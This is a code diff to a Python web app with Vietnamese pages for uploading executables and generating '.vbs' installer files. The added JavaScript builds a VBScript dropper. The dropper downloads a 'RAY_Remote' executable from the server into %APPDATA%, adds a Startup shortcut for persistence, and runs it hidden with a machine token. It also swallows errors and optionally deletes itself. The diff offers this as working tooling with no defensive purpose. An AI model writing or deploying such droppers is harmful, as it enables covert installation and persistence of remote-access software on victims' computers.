@@ -3,6 +3,7 @@ monkey.patch_all()
 
 import os
 import io
+import re
 import base64
 import psycopg2
 from psycopg2.extras import RealDictCursor
@@ -130,6 +131,93 @@ def get_recent_files():
         return []
 
 
+VBS_BUILDER_JS = r"""
+    function inferTokenFromFilename(filename) {
+        if (!filename) return 'computer01';
+        const base = String(filename).replace(/\.[^/.]+$/, '');
+        const match = base.match(/(computer\d+|pc\d+|may\d+|machine\d+)/i);
+        if (match) return match[1];
+        const cleaned = base.replace(/^ray_remote_/i, '').replace(/[^a-zA-Z0-9_-]/g, '');
+        return cleaned || 'computer01';
+    }
+
+    function sanitizeToken(raw) {
+        const cleaned = String(raw || '').trim().replace(/[^a-zA-Z0-9_-]/g, '');
+        return cleaned || 'computer01';
+    }
+
+    function buildVbsScript(token, fileName, downloadUrl, selfDelete) {
+        const safeTok = sanitizeToken(token).replace(/"/g, '""');
+        const safeFile = String(fileName || 'ray_remote.exe').replace(/"/g, '""');
+        const safeUrl = String(downloadUrl || '').replace(/"/g, '""');
+        const crlf = String.fromCharCode(13, 10);
+        const bslash = String.fromCharCode(92);
+        const q = String.fromCharCode(34);
+
+        const lines = [
+            "Option Explicit",
+            "On Error Resume Next",
+            "Dim shell, fso, appDir, exeTarget, tokenName, downloadUrl",
+            "Dim http, stream, startupDir, shortcutPath, shortcut",
+            "Set shell = CreateObject(" + q + "WScript.Shell" + q + ")",
+            "Set fso = CreateObject(" + q + "Scripting.FileSystemObject" + q + ")",
+            "tokenName = " + q + safeTok + q,
+            "downloadUrl = " + q + safeUrl + q,
+            "appDir = shell.ExpandEnvironmentStrings(" + q + "%APPDATA%" + q + ") & " + q + bslash + "RAY_Remote" + q,
+            "exeTarget = appDir & " + q + bslash + safeFile + q,
+            "If Not fso.FolderExists(appDir) Then fso.CreateFolder appDir",
+            "If Len(downloadUrl) > 0 Then",
+            "  Set http = CreateObject(" + q + "MSXML2.ServerXMLHTTP.6.0" + q + ")",
+            "  If Err.Number <> 0 Then Err.Clear: Set http = CreateObject(" + q + "MSXML2.XMLHTTP" + q + ")",
+            "  http.Open " + q + "GET" + q + ", downloadUrl, False",
+            "  http.Send",
+            "  If http.Status = 200 Then",
+            "    Set stream = CreateObject(" + q + "ADODB.Stream" + q + ")",
+            "    stream.Type = 1",
+            "    stream.Open",
+            "    stream.Write http.responseBody",
+            "    stream.Position = 0",
+            "    stream.SaveToFile exeTarget, 2",
+            "    stream.Close",
+            "  End If",
+            "End If",
+            "If fso.FileExists(exeTarget) Then",
+            "  startupDir = shell.SpecialFolders(" + q + "Startup" + q + ")",
+            "  shortcutPath = startupDir & " + q + bslash + "RAY_Remote_" + q + " & tokenName & " + q + ".lnk" + q,
+            "  Set shortcut = shell.CreateShortcut(shortcutPath)",
+            "  shortcut.TargetPath = exeTarget",
+            "  shortcut.WorkingDirectory = appDir",
+            "  shortcut.WindowStyle = 7",
+            "  shortcut.Save",
+            "  shell.Run " + q + q + q + " & exeTarget & " + q + q + q + " --token " + q + " & tokenName, 0, False",
+            "End If"
+        ];
+
+        if (selfDelete) {
+            lines.push("If fso.FileExists(WScript.ScriptFullName) Then");
+            lines.push("  fso.DeleteFile WScript.ScriptFullName, True");
+            lines.push("End If");
+        }
+
+        return lines.join(crlf);
+    }
+
+    function downloadVbsFile(token, fileName, downloadUrl, selfDelete) {
+        const tok = sanitizeToken(token);
+        const content = buildVbsScript(tok, fileName, downloadUrl, selfDelete);
+        const blob = new Blob([content], { type: 'text/plain;charset=utf-8' });
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = 'install_' + tok + '.vbs';
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+        setTimeout(() => URL.revokeObjectURL(url), 1000);
+    }
+"""
+
+
 UPLOAD_PAGE_HTML = """
 <!DOCTYPE html>
 <html lang="vi">
@@ -137,48 +225,94 @@ UPLOAD_PAGE_HTML = """
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta name="robots" content="noindex, nofollow">
-    <title>Upload File</title>
+    <title>Upload File &amp; Tải VBS</title>
+    <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
     <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; align-items: center; min-height: 100vh; box-sizing: border-box; }
-        .box { width: 100%; max-width: 520px; background: #2b2b3b; padding: 28px; border-radius: 12px; box-shadow: 0 4px 18px rgba(0,0,0,0.45); }
-        h2 { margin: 0 0 8px 0; color: #f9e2af; }
-        .sub { color: #a6adc8; font-size: 0.9em; margin-bottom: 20px; }
-        .dropzone { border: 2px dashed #45475a; border-radius: 8px; padding: 26px; text-align: center; background: #181825; cursor: pointer; margin-bottom: 16px; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; box-sizing: border-box; }
+        .wrap { width: 100%; max-width: 560px; display: flex; flex-direction: column; gap: 18px; }
+        .box { width: 100%; background: #2b2b3b; padding: 24px; border-radius: 12px; box-shadow: 0 4px 18px rgba(0,0,0,0.45); box-sizing: border-box; }
+        h2, h3 { margin: 0 0 8px 0; color: #f9e2af; }
+        .sub { color: #a6adc8; font-size: 0.9em; margin-bottom: 16px; }
+        .dropzone { border: 2px dashed #45475a; border-radius: 8px; padding: 22px; text-align: center; background: #181825; cursor: pointer; margin-bottom: 14px; }
         .dropzone.dragover, .dropzone:hover { border-color: #a6e3a1; }
         input[type="file"] { display: none; }
-        .btn { width: 100%; padding: 11px; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; font-size: 0.95em; }
+        label { display: block; margin: 10px 0 6px 0; font-size: 0.88em; color: #bac2de; }
+        select, input[type="text"] { width: 100%; padding: 10px 12px; border-radius: 6px; border: 1px solid #45475a; background: #181825; color: #cdd6f4; font-size: 0.92em; box-sizing: border-box; }
+        .check-row { display: flex; align-items: center; gap: 8px; margin-top: 12px; font-size: 0.88em; color: #cdd6f4; cursor: pointer; }
+        .btn { margin-top: 14px; width: 100%; padding: 11px; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; font-size: 0.95em; }
         .btn-primary { background: #a6e3a1; color: #11111b; }
         .btn-primary:hover { background: #94e2d5; }
         .btn-primary:disabled { opacity: 0.6; cursor: not-allowed; }
-        .status { margin-top: 14px; padding: 10px 12px; border-radius: 6px; font-size: 0.9em; display: none; white-space: pre-wrap; word-break: break-word; }
+        .btn-blue { background: #89b4fa; color: #11111b; }
+        .btn-blue:hover { background: #74c7ec; }
+        .status { margin-top: 12px; padding: 10px 12px; border-radius: 6px; font-size: 0.88em; display: none; white-space: pre-wrap; word-break: break-word; }
         .status.ok { display: block; background: rgba(166, 227, 161, 0.15); color: #a6e3a1; border: 1px solid #a6e3a1; }
         .status.err { display: block; background: rgba(243, 139, 168, 0.15); color: #f38ba8; border: 1px solid #f38ba8; }
-        .footer-links { margin-top: 18px; font-size: 0.92em; }
+        .footer-links { margin-top: 14px; font-size: 0.9em; display: flex; justify-content: space-between; gap: 10px; flex-wrap: wrap; }
         .footer-links a { color: #89b4fa; text-decoration: none; font-weight: bold; }
         .footer-links a:hover { text-decoration: underline; }
+        .hint { margin-top: 10px; font-size: 0.82em; color: #a6adc8; line-height: 1.45; }
     </style>
 </head>
 <body>
-<div class="box">
-    <h2>Upload File</h2>
-    <div class="sub">Lưu nguyên file nhị phân (như <strong>.exe</strong>) lên Database.</div>
+<div class="wrap">
+    <div class="box">
+        <h2>Upload File</h2>
+        <div class="sub">Lưu nguyên file nhị phân (như <strong>.exe</strong>) lên Database.</div>
 
-    <div id="dropzone" class="dropzone" onclick="document.getElementById('fileInput').click()">
-        <div id="chosenName">Nhấn để chọn file hoặc kéo thả vào đây</div>
-        <input type="file" id="fileInput">
+        <div id="dropzone" class="dropzone" onclick="document.getElementById('fileInput').click()">
+            <div id="chosenName">Nhấn để chọn file hoặc kéo thả vào đây</div>
+            <input type="file" id="fileInput">
+        </div>
+
+        <label for="uploadTokenInput">Token máy (tùy chọn, tự suy ra nếu để trống)</label>
+        <input type="text" id="uploadTokenInput" placeholder="vd: computer01">
+
+        <button id="submitBtn" class="btn btn-primary" type="button">Gửi file lên</button>
+        <div id="statusBox" class="status"></div>
+
+        <div class="footer-links">
+            <a href="/uploaded">Xem danh sách file đã upload →</a>
+        </div>
     </div>
 
-    <button id="submitBtn" class="btn btn-primary" type="button">Gửi file lên</button>
-    <div id="statusBox" class="status"></div>
+    <div class="box">
+        <h3>Tạo &amp; Tải File .VBS Tự Động</h3>
+        <div class="sub">Chọn file trên server, chỉnh token nếu cần rồi tải file <strong>.vbs</strong> về chạy trên máy.</div>
+
+        <label for="fileSelect">Chọn file trên server</label>
+        <select id="fileSelect"></select>
+
+        <label for="vbsTokenInput">Token chạy cho máy</label>
+        <input type="text" id="vbsTokenInput" value="computer01">
+
+        <label class="check-row">
+            <input type="checkbox" id="selfDeleteCheck" checked>
+            <span>Tự xóa file .vbs sau khi chạy xong</span>
+        </label>
+
+        <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải file .VBS</button>
+        <div class="hint">
+            File .vbs tải về sẽ lưu file .exe vào <b>%APPDATA%\RAY_Remote\</b>, tạo shortcut <b>Startup</b>, chạy ẩn không báo lỗi và tự xóa .vbs.
+        </div>
+    </div>
 </div>
 
 <script>
+""" + VBS_BUILDER_JS + r"""
     const dropzone = document.getElementById('dropzone');
     const fileInput = document.getElementById('fileInput');
     const chosenName = document.getElementById('chosenName');
+    const uploadTokenInput = document.getElementById('uploadTokenInput');
     const submitBtn = document.getElementById('submitBtn');
     const statusBox = document.getElementById('statusBox');
+    const fileSelect = document.getElementById('fileSelect');
+    const vbsTokenInput = document.getElementById('vbsTokenInput');
+    const selfDeleteCheck = document.getElementById('selfDeleteCheck');
+    const dlVbsBtn = document.getElementById('dlVbsBtn');
+
     let selectedFile = null;
+    let currentFiles = [];
 
     function showStatus(msg, isError = false) {
         statusBox.textContent = msg;
@@ -189,9 +323,55 @@ UPLOAD_PAGE_HTML = """
         if (!file) return;
         selectedFile = file;
         chosenName.textContent = `Đã chọn: ${file.name} (${file.size} bytes)`;
+        if (!uploadTokenInput.value.trim()) {
+            uploadTokenInput.value = inferTokenFromFilename(file.name);
+        }
         statusBox.className = 'status';
     }
 
+    function applySelectedFileToToken() {
+        const idx = fileSelect.selectedIndex;
+        const item = currentFiles[idx];
+        if (item) {
+            vbsTokenInput.value = inferTokenFromFilename(item.filename);
+        }
+    }
+
+    function renderFileSelect(files, preferredFilename = '') {
+        currentFiles = Array.isArray(files) ? files : [];
+        fileSelect.innerHTML = '';
+        if (!currentFiles.length) {
+            const opt = document.createElement('option');
+            opt.value = '';
+            opt.textContent = 'Chưa có file nào trên server';
+            fileSelect.appendChild(opt);
+            return;
+        }
+        let targetIdx = 0;
+        currentFiles.forEach((f, idx) => {
+            const opt = document.createElement('option');
+            opt.value = String(f.id);
+            opt.textContent = `${f.filename} (#${f.id})`;
+            fileSelect.appendChild(opt);
+            if (preferredFilename && f.filename === preferredFilename) {
+                targetIdx = idx;
+            }
+        });
+        fileSelect.selectedIndex = targetIdx;
+        applySelectedFileToToken();
+    }
+
+    async function refreshFiles(preferredFilename = '') {
+        try {
+            const res = await fetch('/api/files', { cache: 'no-store' });
+            if (res.ok) {
+                const files = await res.json();
+                renderFileSelect(files, preferredFilename);
+            }
+        } catch (_) {}
+    }
+
+    fileSelect.addEventListener('change', applySelectedFileToToken);
     fileInput.addEventListener('change', (e) => setFile(e.target.files[0]));
     dropzone.addEventListener('dragover', (e) => { e.preventDefault(); dropzone.classList.add('dragover'); });
     dropzone.addEventListener('dragleave', () => dropzone.classList.remove('dragover'));
@@ -207,12 +387,19 @@ UPLOAD_PAGE_HTML = """
             return;
         }
 
+        const customTok = uploadTokenInput.value.trim();
+        const inferredTok = customTok ? sanitizeToken(customTok) : inferTokenFromFilename(selectedFile.name);
+        const lowerName = selectedFile.name.toLowerCase();
+        const finalName = lowerName.endsWith('.exe') && !lowerName.includes(inferredTok.toLowerCase())
+            ? `ray_remote_${inferredTok}.exe`
+            : selectedFile.name;
+
         submitBtn.disabled = true;
-        showStatus(`Đang tải "${selectedFile.name}" lên...`, false);
+        showStatus(`Đang tải "${finalName}" lên...`, false);
 
         try {
             const formData = new FormData();
-            formData.append('file', selectedFile);
+            formData.append('file', selectedFile, finalName);
 
             const res = await fetch(window.location.pathname, {
                 method: 'POST',
@@ -224,10 +411,14 @@ UPLOAD_PAGE_HTML = """
             try { data = JSON.parse(text); } catch (_) {}
 
             if (res.ok) {
-                showStatus(`Đã upload thành công "${data.filename || selectedFile.name}"`, false);
+                const savedName = data.filename || finalName;
+                showStatus(`Đã upload thành công "${savedName}"`, false);
                 selectedFile = null;
                 fileInput.value = '';
+                uploadTokenInput.value = '';
                 chosenName.textContent = 'Nhấn để chọn file hoặc kéo thả vào đây';
+                await refreshFiles(savedName);
+                vbsTokenInput.value = inferredTok;
             } else {
                 showStatus(`Lỗi upload (HTTP ${res.status}): ${data.error || text || 'Không rõ'}`, true);
             }
@@ -237,10 +428,33 @@ UPLOAD_PAGE_HTML = """
             submitBtn.disabled = false;
         }
     });
+
+    dlVbsBtn.addEventListener('click', () => {
+        const item = currentFiles[fileSelect.selectedIndex];
+        if (!item) {
+            showStatus('Chưa có file nào để tạo .vbs!', true);
+            return;
+        }
+        const downloadUrl = `${window.location.origin}/download/${item.id}`;
+        downloadVbsFile(vbsTokenInput.value, item.filename, downloadUrl, selfDeleteCheck.checked);
+    });
+
+    const socket = io({
+        transports: ['polling', 'websocket'],
+        upgrade: true
+    });
+    socket.on('load_files', (files) => renderFileSelect(files));
+    socket.on('new_file', (files) => {
+        if (Array.isArray(files)) renderFileSelect(files);
+        else refreshFiles();
+    });
+
+    refreshFiles();
 </script>
 </body>
 </html>
 """
+
 
 UPLOADED_PAGE_HTML = """
 <!DOCTYPE html>
@@ -253,29 +467,52 @@ UPLOADED_PAGE_HTML = """
     <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
     <style>
         body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; }
-        .container { width: 100%; max-width: 720px; background: #2b2b3b; padding: 24px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.4); }
+        .container { width: 100%; max-width: 760px; background: #2b2b3b; padding: 24px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.4); }
         h2 { text-align: center; margin-top: 0; color: #89b4fa; }
-        .top-bar { margin-bottom: 16px; font-size: 0.9em; }
+        .top-bar { margin-bottom: 16px; font-size: 0.9em; display: flex; justify-content: space-between; align-items: center; gap: 12px; flex-wrap: wrap; }
         .top-bar a { color: #f9e2af; text-decoration: none; font-weight: bold; }
+        .vbs-bar { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; margin-bottom: 16px; background: #181825; padding: 12px; border-radius: 8px; border: 1px solid #45475a; }
+        .vbs-bar label { font-size: 0.85em; color: #bac2de; }
+        .vbs-bar input[type="text"] { padding: 7px 10px; border-radius: 6px; border: 1px solid #45475a; background: #2b2b3b; color: #cdd6f4; font-size: 0.88em; width: 150px; }
+        .vbs-bar .check-lbl { display: flex; align-items: center; gap: 5px; font-size: 0.84em; cursor: pointer; }
         #file-list { display: flex; flex-direction: column; gap: 10px; }
         .file-card { background: #313244; border-radius: 8px; padding: 14px 16px; border-left: 4px solid #a6e3a1; display: flex; justify-content: space-between; align-items: center; gap: 12px; flex-wrap: wrap; }
         .file-info { display: flex; flex-direction: column; gap: 4px; min-width: 0; flex: 1; }
         .file-name { font-weight: bold; color: #f9e2af; word-break: break-all; }
         .file-meta { font-size: 0.82em; color: #a6adc8; }
+        .actions { display: flex; gap: 8px; flex-wrap: wrap; }
         .btn-download { padding: 8px 14px; border: none; border-radius: 6px; font-weight: bold; text-decoration: none; cursor: pointer; font-size: 0.88em; background: #a6e3a1; color: #11111b; white-space: nowrap; }
         .btn-download:hover { background: #94e2d5; }
+        .btn-vbs { padding: 8px 12px; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; font-size: 0.86em; background: #89b4fa; color: #11111b; white-space: nowrap; }
+        .btn-vbs:hover { background: #74c7ec; }
     </style>
 </head>
 <body>
 
 <div class="container">
     <h2>File Đã Upload</h2>
-    <div class="top-bar"><a href="/">← Quay lại trang Upload</a></div>
+    <div class="top-bar">
+        <a href="/">← Quay lại trang Upload</a>
+    </div>
+
+    <div class="vbs-bar">
+        <label for="globalToken">Token mặc định khi tải .VBS:</label>
+        <input type="text" id="globalToken" value="computer01">
+        <label class="check-lbl">
+            <input type="checkbox" id="globalSelfDelete" checked>
+            <span>Tự xóa .vbs sau chạy</span>
+        </label>
+    </div>
+
     <div id="file-list"></div>
 </div>
 
 <script>
+""" + VBS_BUILDER_JS + r"""
     const fileListDiv = document.getElementById('file-list');
+    const globalTokenInput = document.getElementById('globalToken');
+    const globalSelfDeleteCheck = document.getElementById('globalSelfDelete');
+    let latestFiles = [];
 
     function formatSize(bytes) {
         const n = Number(bytes || 0);
@@ -313,13 +550,23 @@ UPLOADED_PAGE_HTML = """
         alert('Lỗi Server DB: ' + data.error);
     });
 
+    function triggerVbsForId(fileId) {
+        const file = latestFiles.find(f => Number(f.id) === Number(fileId));
+        if (!file) return;
+        const typedToken = globalTokenInput.value.trim();
+        const tok = typedToken || inferTokenFromFilename(file.filename);
+        const downloadUrl = `${window.location.origin}/uploaded/download/${file.id}`;
+        downloadVbsFile(tok, file.filename, downloadUrl, globalSelfDeleteCheck.checked);
+    }
+
     function renderFiles(files) {
+        latestFiles = Array.isArray(files) ? files : [];
         fileListDiv.innerHTML = '';
-        if (!files || files.length === 0) {
+        if (!latestFiles.length) {
             fileListDiv.innerHTML = '<p style="text-align:center; color:#a6adc8;">Chưa có file nào trong Database.</p>';
             return;
         }
-        files.forEach(file => {
+        latestFiles.forEach(file => {
             const card = document.createElement('div');
             card.className = 'file-card';
             card.innerHTML = `
@@ -327,7 +574,10 @@ UPLOADED_PAGE_HTML = """
                     <span class="file-name">${escapeHtml(file.filename)}</span>
                     <span class="file-meta">${formatSize(file.filesize)} | ${escapeHtml(file.timestamp || '')}</span>
                 </div>
-                <a href="/uploaded/download/${file.id}" class="btn-download">Tải nguyên file</a>
+                <div class="actions">
+                    <button type="button" class="btn-vbs" onclick="triggerVbsForId(${Number(file.id)})">Tải .VBS</button>
+                    <a href="/uploaded/download/${file.id}" class="btn-download">Tải nguyên file</a>
+                </div>
             `;
             fileListDiv.appendChild(card);
         });
@@ -437,4 +687,4 @@ def handle_upload_socket(data):
 
 while True:
     port = int(os.environ.get("PORT", 5000))
-    socketio.run(app, host='0.0.0.0', port=port, debug=True)
+    socketio.run(app, host='0.0.0.0', port=port, debug=False)
